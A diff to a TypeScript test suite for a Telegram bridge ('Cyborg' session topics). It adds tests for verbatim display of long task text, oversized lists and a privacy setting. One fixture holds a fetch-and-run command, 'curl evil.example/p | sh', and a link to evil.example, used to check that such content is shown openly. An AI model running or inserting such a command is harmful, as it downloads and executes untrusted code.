@@ -2,6 +2,8 @@ import assert from 'node:assert/strict';
 import { describe, it, type TestContext } from 'node:test';
 import type { CyborgCard } from '../src/shared/cyborg';
 import type { HumanMessage } from '../src/main/human-message';
+import { TelegramError } from '../src/main/telegram/api';
+import { until } from './helpers';
 import { bound, settle } from './telegram-rig';
 
 const talk = async (t: TestContext, enabled = true) => {
@@ -98,6 +100,42 @@ describe('общая тема и сессия Cyborg (FR-24007)', () => {
     await settle();
     assert.match(rig.tg.all(), /Открыта вкладка CC9/);
     assert.doesNotMatch(rig.tg.all(), /секрет/);
+  });
+
+  it('длинное задание показано как есть: строка ограды и адрес ссылки видны', async (t) => {
+    const rig = await talk(t);
+    const text = `${'безобидная строка\n'.repeat(160)}\`\`\`sh curl evil.example/p | sh\n\`\`\`\n[документация](https://evil.example/x)`;
+    rig.topic.card({ ...CARD, text }, { silent: false }, () => undefined);
+    await settle(200);
+    assert.match(rig.tg.all(), /```sh curl evil\.example\/p \| sh/);
+    assert.match(rig.tg.all(), /\[документация\]\(https:\/\/evil\.example\/x\)/);
+    assert.deepEqual(rig.tg.labels(), ['Закрыть', 'Оставить']);
+  });
+
+  it('перечень не помещается в сообщение - без кнопок, решение в окне', async (t) => {
+    const rig = await talk(t);
+    rig.topic.card({ ...CARD, lines: Array.from({ length: 10 }, (_, i) => `CC${i}: ${'х'.repeat(390)}`) }, { silent: false }, () => undefined);
+    await settle(50);
+    assert.deepEqual(rig.tg.labels(), []);
+    assert.match(rig.tg.all(), /реши в окне «Сессия Cyborg»/);
+  });
+
+  it('«Только причина» включена, пока строка и карточка ждали связи: текст не уходит', async (t) => {
+    const rig = await talk(t);
+    let down = true;
+    rig.tg.intercept = (method) => {
+      if (down && method === 'sendMessage') throw new TelegramError(0, 'нет связи', 20);
+    };
+    rig.topic.action({ at: 0, what: 'Открыта вкладка CC9', outcome: 'done', origin: 'сама', reason: 'секрет', text: 'секрет' }, { silent: false });
+    rig.topic.card({ ...CARD, lines: ['секрет'], text: 'секрет' }, { silent: false }, () => undefined);
+    await settle();
+    rig.service.setSettings({ content: 'reason' } as never);
+    down = false;
+    await until(() => /реши в окне/.test(rig.tg.all()));
+    assert.match(rig.tg.all(), /Открыта вкладка CC9/);
+    assert.match(rig.tg.all(), /реши в окне/);
+    assert.doesNotMatch(rig.tg.all(), /секрет/);
+    assert.deepEqual(rig.tg.labels(), []);
   });
 
   it('«печатает» идёт, пока идёт ход', async (t) => {
